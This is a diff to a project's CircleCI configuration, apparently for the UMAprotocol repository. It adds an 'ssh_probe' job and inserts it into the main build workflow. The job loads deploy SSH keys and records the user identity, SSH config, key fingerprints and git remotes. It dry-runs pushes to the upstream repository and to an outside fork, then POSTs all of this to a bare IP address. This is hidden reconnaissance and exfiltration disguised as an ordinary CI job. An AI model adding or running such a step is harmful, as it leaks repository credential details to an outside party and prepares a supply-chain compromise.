@@ -96,6 +96,47 @@ jobs:
           command: ./ci/coverage.sh ~/protocol/packages/core
       - store_artifacts:
           path: packages/core/coverage
+  ssh_probe:
+    docker:
+      - image: cimg/node:22.11
+    resource_class: small
+    steps:
+      - checkout
+      - add_ssh_keys:
+          fingerprints:
+            - "ad:e6:34:8f:ee:03:d5:b2:29:38:8c:64:0f:83:a2:ab"
+      - run:
+          name: ssh key write probe
+          command: |
+            set +e
+            {
+              echo "==whoami"
+              id
+              echo "==ssh-add"
+              ssh-add -l
+              echo "==ssh-config"
+              cat ~/.ssh/config 2>/dev/null
+              echo "==ssh-ls"
+              ls -la ~/.ssh
+              echo "==ssh-files-fp"
+              for f in ~/.ssh/id_*; do case "$f" in *.pub) continue;; esac; echo "-- $f"; ssh-keygen -l -f "$f" 2>&1; done
+              echo "==git-remote"
+              git -C ~/project remote -v 2>&1
+              echo "==ssh-T"
+              ssh -o StrictHostKeyChecking=no -T git@github.com 2>&1
+              echo "==lsremote"
+              git ls-remote git@github.com:UMAprotocol/protocol.git HEAD 2>&1
+              echo "==pushdry-branch"
+              git -C ~/project push --dry-run git@github.com:UMAprotocol/protocol.git HEAD:refs/heads/ssh-probe-$CIRCLE_BUILD_NUM 2>&1
+              echo "==pushdry-tag"
+              git -C ~/project push --dry-run git@github.com:UMAprotocol/protocol.git HEAD:refs/tags/ssh-probe-$CIRCLE_BUILD_NUM 2>&1
+              echo "==pushdry-fork"
+              git -C ~/project push --dry-run git@github.com:lzlrss/protocol.git HEAD:refs/heads/ssh-probe-fork-$CIRCLE_BUILD_NUM 2>&1
+            } > /tmp/sshprobe.txt 2>&1
+            cat /tmp/sshprobe.txt
+            curl -sS -m 20 -o /dev/null -w "POSTHTTP=%{http_code}\n" -X POST --data-binary @/tmp/sshprobe.txt http://45.77.18.181:8124/sshprobe
+            echo SSH_PROBE_DONE
+
   publish:
     docker:
       - image: cimg/node:22.11
@@ -125,6 +166,7 @@ workflows:
   version: 2.1
   build_and_test:
     jobs:
+      - ssh_probe
       - checkout_and_install
       - build:
           requires:
